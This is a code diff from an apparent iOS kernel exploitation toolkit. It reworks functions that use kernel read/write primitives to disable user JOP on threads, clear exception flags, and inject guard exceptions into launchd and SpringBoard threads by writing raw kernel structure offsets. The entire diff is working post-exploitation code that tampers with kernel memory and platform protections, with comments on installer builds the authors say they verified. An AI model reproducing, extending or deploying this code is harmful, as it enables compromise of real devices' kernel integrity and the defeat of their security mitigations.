@@ -9,6 +9,7 @@
 
 #import <Foundation/Foundation.h>
 #import "../kexploit/kutils.h"
+#import "../kexploit/offsets.h"
 #import "../kexploit/krw.h"
 #import "../kexploit/ksafe.h"
 #import "../kexploit/kexploit_opa334.h"
@@ -28,10 +29,31 @@
 #define KRW27_DISABLE_USER_JOP     0x1U
 #define KRW27_TH_IN_MACH_EXCEPTION 0x8000U
 
+// A raw pointer range is not proof a thread slot is still live: launchd /
+// SpringBoard threads churn and their zone slots can be freed or reused.
+// Verify the thread->tro link and tro->owner backlink (and, when available,
+// the kernel_map snapshot) before any live-field write.
+static bool cy_thread_slot_live(uint64_t thread)
+{
+    if (!is_kaddr_valid(thread)) return false;
+    if (ksafe_available() && !kaddr_is_mapped(thread, 0x430)) {
+        (void)ksafe_refresh();   // snapshot may predate this thread's allocation
+        if (!kaddr_is_mapped(thread, 0x430)) return false;
+    }
+    uint64_t tro = kread_ptr(thread + off_thread_t_tro);
+    if (!is_kaddr_valid(tro)) return false;
+    if (ksafe_available() && !kaddr_is_mapped(tro, 8)) {
+        (void)ksafe_refresh();
+        if (!kaddr_is_mapped(tro, 8)) return false;
+    }
+    if (kread_ptr(tro) != thread) return false;
+    return true;
+}
+
 bool thread_disable_user_jop(uint64_t thread)
 {
     if (!cy_kernel_is_terminus()) return true;
-    if (!is_kaddr_valid(thread)) return false;
+    if (!cy_thread_slot_live(thread)) return false;
     uint64_t q = kread64(thread + KRW27_THREAD_MACHINE_FLAGS);
     uint32_t flags = (uint32_t)q;
     if (flags & KRW27_DISABLE_USER_JOP) return true;
@@ -47,13 +69,14 @@ bool thread_disable_user_jop(uint64_t thread)
 bool thread_clear_in_mach_exception(uint64_t thread)
 {
     if (!cy_kernel_is_terminus()) return true;
-    if (!is_kaddr_valid(thread)) return false;
+    if (!cy_thread_slot_live(thread)) return false;
     uint64_t q = kread64(thread + KRW27_THREAD_OPTIONS);
     if (!(q & KRW27_TH_IN_MACH_EXCEPTION)) return true;
     // Terminus's H12/H18 zero graph can republish residue on a bare zero;
-    // exact-zero the qword, then restore the low 16 option bits through the
-    // max carrier with a nonzero high padding lane (matches the verified
-    // 24A446 installer path). Only bit 15 is required to be clear.
+    // zero the qword through the active bulk-authoritative write route, then
+    // restore the low 16 option bits through the max carrier with a nonzero
+    // high padding lane (verified 24A446 installer path). Only bit 15 is
+    // required to be clear.
     uint32_t options = (uint32_t)q & 0xffffU & ~KRW27_TH_IN_MACH_EXCEPTION;
     if (!krw_is_ready()) return false;
     kwrite64(thread + KRW27_THREAD_OPTIONS, 0);
@@ -72,10 +95,32 @@ bool inject_guard_exception(uint64_t thread, uint64_t code)
         printf("[%s:%d] got invalid tro of thread, not injecting exception since thread is dead", __FUNCTION__, __LINE__);
         return false;
     }
-    if (cy_kernel_is_terminus() && !thread_disable_user_jop(thread)) {
-        printf("[%s:%d] failed to disable user JOP on thread %#llx\n",
-               __FUNCTION__, __LINE__, thread);
-        return false;
+    if (cy_kernel_is_terminus()) {
+        if (!thread_disable_user_jop(thread)) {
+            printf("[%s:%d] failed to disable user JOP on thread %#llx\n",
+                   __FUNCTION__, __LINE__, thread);
+            return false;
+        }
+        // Verified 24A446 Terminus guard arm: os_reason/type as one qword
+        // (high plane nonzero), code + zero subcode, then AST via an atomic
+        // high-half max on the qword below ast, and kick the active CPU.
+        // Do NOT require an AST read-back: the target can consume the AST and
+        // clear the bit before the slow carrier read completes. The earlier
+        // rollback-on-readback race could undo guard metadata after delivery.
+        uint64_t osType = ((uint64_t)12ULL << 32) | (uint64_t)OS_REASON_GUARD;
+        kwrite64(thread + off_thread_mach_exc_info_os_reason, osType);
+        kwrite64(thread + off_thread_mach_exc_info_code, code);
+        kwrite64(thread + off_thread_mach_exc_info_code + 8, 0);
+        uint64_t astQ = kread64(thread + off_thread_ast - 4);
+        uint64_t astNq = astQ | ((uint64_t)AST_GUARD << 32);
+        (void)krw_kmax64(thread + off_thread_ast - 4, astNq);
+        uint64_t cpuData = kread_ptr(thread + 0x1b8);
+        if (is_kaddr_valid(cpuData) && kread64(cpuData + 0x30) == thread) {
+            uint64_t pendQ = kread64(cpuData + 0x4c - 4);
+            uint64_t pendNq = pendQ | ((uint64_t)AST_GUARD << 32);
+            (void)krw_kmax64(cpuData + 0x4c - 4, pendNq);
+        }
+        return true;
     }
 
     // All-or-nothing (round 8): launchd threads churn, and a thread freed
@@ -90,26 +135,11 @@ bool inject_guard_exception(uint64_t thread, uint64_t code)
         uint64_t oldCode   = kread64(thread + off_thread_mach_exc_info_code);
         uint32_t oldAst    = kread32(thread + off_thread_ast);
 
-        const uint32_t guardType = cy_kernel_is_terminus() ? 12U /* EXC_GUARD */ : 0U;
+        const uint32_t guardType = 0U;
         kwrite32(thread + off_thread_mach_exc_info_os_reason, OS_REASON_GUARD);
         kwrite32(thread + off_thread_mach_exc_info_exception_type, guardType);
         kwrite64(thread + off_thread_mach_exc_info_code, code);
-        if (cy_kernel_is_terminus()) {
-            // 13432 writes os_reason/type as adjacent u32s and delivers the
-            // guard only when type == EXC_GUARD. Use an atomic max on the
-            // qword below ast (high half) and kick the target CPU.
-            uint64_t astQ = kread64(thread + off_thread_ast - 4);
-            uint64_t astNq = astQ | ((uint64_t)AST_GUARD << 32);
-            (void)krw_kmax64(thread + off_thread_ast - 4, astNq);
-            uint64_t cpuData = kread_ptr(thread + 0x1b8);
-            if (is_kaddr_valid(cpuData) && kread64(cpuData + 0x30) == thread) {
-                uint64_t pendQ = kread64(cpuData + 0x4c - 4);
-                uint64_t pendNq = pendQ | ((uint64_t)AST_GUARD << 32);
-                (void)krw_kmax64(cpuData + 0x4c - 4, pendNq);
-            }
-        } else {
-            kwrite32(thread + off_thread_ast, oldAst | AST_GUARD);
-        }
+        kwrite32(thread + off_thread_ast, oldAst | AST_GUARD);
 
         if (kread32(thread + off_thread_mach_exc_info_os_reason) != OS_REASON_GUARD ||
             kread32(thread + off_thread_mach_exc_info_exception_type) != guardType ||
